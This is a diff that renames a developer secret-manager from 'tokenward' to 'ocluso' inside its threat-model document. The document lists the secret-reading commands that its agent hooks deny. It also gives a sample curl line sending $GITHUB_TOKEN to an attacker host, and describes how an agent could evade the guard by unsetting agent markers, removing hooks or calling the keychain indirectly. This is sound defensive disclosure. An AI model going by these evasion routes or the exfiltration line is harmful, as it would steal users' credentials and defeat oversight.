@@ -15,16 +15,16 @@
 4. **Remote parties**: anyone who later reads CI logs, plan files, state, transcripts or chat
    history.
 
-## What tokenward protects against
+## What ocluso protects against
 
 | Threat | Mitigation |
 |---|---|
 | Tokens in plaintext files: rc files, `.env`, history | Values exist only in the Keychain/Secret Service. Metadata has no value field. `scan-rc` finds rc exports, and `cleanup` removes rc lines and history entries whose value is already stored, after asking. Tests grep the whole sandbox for values |
 | Lost exports and copies in shell history | Values are never on a command line. Entry is a hidden prompt, stdin or `--from-env`. Keychain writes pass the value over stdin, so it never appears in argv or `ps` |
-| A token in **every** process's environment (`export` in `.zshrc`) | Tokens are injected only into the one child process that needs them. Bindings are by command (`--for tofu`) or by repo (`.tokenward.toml`) |
+| A token in **every** process's environment (`export` in `.zshrc`) | Tokens are injected only into the one child process that needs them. Bindings are by command (`--for tofu`) or by repo (`.ocluso.toml`) |
 | **Accidental** exposure in agent context: debug logs, env dumps, error messages, verbose curl | Streaming masking of raw, base64 (all alignments, std and URL-safe), JSON-escaped and URL-escaped forms, correct across chunk boundaries |
 | An agent naively trying to read a value (`echo $X`, `printenv`, `security … -w`, `secret-tool lookup`, `ps eww`, `/proc/*/environ`, clipboard right after you copied a token, reading rc files that export secrets) | The Claude Code and Codex PreToolUse hooks (Codex: once approved with `/hooks`) and the Cursor beforeShellExecution hook deny with guidance. They also cover printing secrets with other CLIs (`vault`, `aws`, `gcloud`, `gh auth token`…). Agent-shell wrapper functions cover the keychain CLIs. The tool refuses `copy`/`--no-mask`/`rotate`/`edit`/`rm`/`setup` in agent context |
-| **A repository that asks for your tokens.** A cloned repo's `.tokenward.toml` names tokens, and the commands it runs execute that repo's code (Terraform providers, build scripts, test hooks) | The file is a request. Nothing it declares is injected until you approve it on this machine with `tokenward trust`, which shows what is requested. The approval lives outside the repo and is tied to what the file asks for, so a later commit that asks for more is ignored until approved again. A symlinked file is refused, so one repo can't borrow another's approval, and an approval doesn't carry over to a different directory that later appears at the same path. Agents can't approve it: `trust` refuses them, and the guard blocks the command, edits to the approvals file (shell and Write/Edit tools) and attempts to unset the agent markers. The file may hold only plain names; errors about it give a line or entry number and never repeat its text, and an agent is told only about requested tokens that exist on this machine |
+| **A repository that asks for your tokens.** A cloned repo's `.ocluso.toml` names tokens, and the commands it runs execute that repo's code (Terraform providers, build scripts, test hooks) | The file is a request. Nothing it declares is injected until you approve it on this machine with `ocluso trust`, which shows what is requested. The approval lives outside the repo and is tied to what the file asks for, so a later commit that asks for more is ignored until approved again. A symlinked file is refused, so one repo can't borrow another's approval, and an approval doesn't carry over to a different directory that later appears at the same path. Agents can't approve it: `trust` refuses them, and the guard blocks the command, edits to the approvals file (shell and Write/Edit tools) and attempts to unset the agent markers. The file may hold only plain names; errors about it give a line or entry number and never repeat its text, and an agent is told only about requested tokens that exist on this machine |
 | Tokens you don't want any agent to use (prod, billing) | `--no-agents`: never injected into agent processes, explicit use refused |
 | Silent expiry or forgotten rotation | Expiry read from GitHub/GitLab/JWT, rotation policy, warnings, cron exit codes, menu-bar count and notifications |
 | `TF_VAR_*` copies in plan files and state | Provider-native env vars are injected instead (see README) |
@@ -34,21 +34,21 @@
 **An agent with a shell running as you can read any token, if it really tries.** The OS sees
 the agent as you. Some ways it could do it:
 
-- Call `/usr/bin/security find-generic-password -s tokenward -a NAME -w` through anything the
+- Call `/usr/bin/security find-generic-password -s ocluso -a NAME -w` through anything the
   guard doesn't recognise: `python -c "import subprocess…"`, a script written to disk and
   executed, `eval` of an encoded string. Items created by the `security` CLI trust that
   binary, so no prompt appears.
 - Have a child process dump its own environment in a transformed form: `rev`, `cut -c` in
   pieces, character-by-character with sleeps, encryption. Masking only recognises the forms
   listed above.
-- Unset `CLAUDECODE`/`TOKENWARD_AGENT` so tokenward thinks a human is calling, or change them
+- Unset `CLAUDECODE`/`OCLUSO_AGENT` so ocluso thinks a human is calling, or change them
   to the name of an agent that `--agents=` allows, then use
   `copy` or `--no-mask`.
 - Read process memory or attach a debugger to a child holding the token (`lldb -p`,
   `/proc/PID/mem`), or watch the PTY.
-- Edit `~/.claude/settings.json` to remove the hook, or edit tokenward's binary or shims.
+- Edit `~/.claude/settings.json` to remove the hook, or edit ocluso's binary or shims.
 - Make a legitimate tool send the token somewhere: `curl -H "Authorization: $GITHUB_TOKEN"
-  https://attacker` through `tokenward run`. Injection means the value is usable, and
+  https://attacker` through `ocluso run`. Injection means the value is usable, and
   usable means it can be exfiltrated.
 
 The hooks and refusals are a **seatbelt against accidents and naive or prompt-injected
@@ -69,17 +69,17 @@ Other limits:
 - **The audit log is evidence, not proof.** `audit.log` is a file you own, so a same-user
   process can edit it. The guard blocks obvious edits by agents. The system-log mirror is
   harder to rewrite, but a same-user process can still add fake entries to it. The log
-  also only sees what goes *through* tokenward: a direct `security find-generic-password`
+  also only sees what goes *through* ocluso: a direct `security find-generic-password`
   call that slips past the guard won't appear. For a trustworthy trail, ship entries
   off-host (see below).
 - **Setup's backups are plain copies.** The first time setup edits a file it keeps the
-  original in `~/.config/tokenward/backups` (mode 0600). If that file held a secret, so does
-  the copy. `tokenward cleanup` blanks stored values there once the live file no longer has
-  them; secrets tokenward doesn't store stay in the copy.
+  original in `~/.config/ocluso/backups` (mode 0600). If that file held a secret, so does
+  the copy. `ocluso cleanup` blanks stored values there once the live file no longer has
+  them; secrets ocluso doesn't store stay in the copy.
 - **`cleanup` can't reach everything**: terminal scrollback, programs already running with the
   variable, history an open terminal writes back later, and copies in git or other backups.
   Rotating the value is the only complete fix.
-- **Trusting a project trusts its code.** Once you approve a repo's `.tokenward.toml`, the
+- **Trusting a project trusts its code.** Once you approve a repo's `.ocluso.toml`, the
   commands it names receive those tokens, and so does any code those commands run. The
   approval doesn't follow later changes to that code, only changes to what the file asks
   for. Separately, a token you bound to a command with `--for` is injected wherever you
@@ -96,7 +96,7 @@ Other limits:
 
 In increasing order of strength and friction:
 
-0. **Use the 1Password backend (available now: `tokenward backend set 1password`).** Reads
+0. **Use the 1Password backend (available now: `ocluso backend set 1password`).** Reads
    then need the 1Password app to approve the CLI session (Touch ID), so an agent
    triggering a read while you're away gets nothing. You also get 1Password's vault
    policies, sharing and activity reports. Limits: once you approve, the session is cached
@@ -124,6 +124,6 @@ In increasing order of strength and friction:
    - Vault dynamic secrets.
    - OIDC workload identity in CI instead of any stored token.
 
-tokenward's rotation and expiry tracking is meant to make (4) bearable. Its storage layer
+ocluso's rotation and expiry tracking is meant to make (4) bearable. Its storage layer
 (`internal/keyring`) is a single interface, so a broker or user-presence backend can be
 swapped in later.
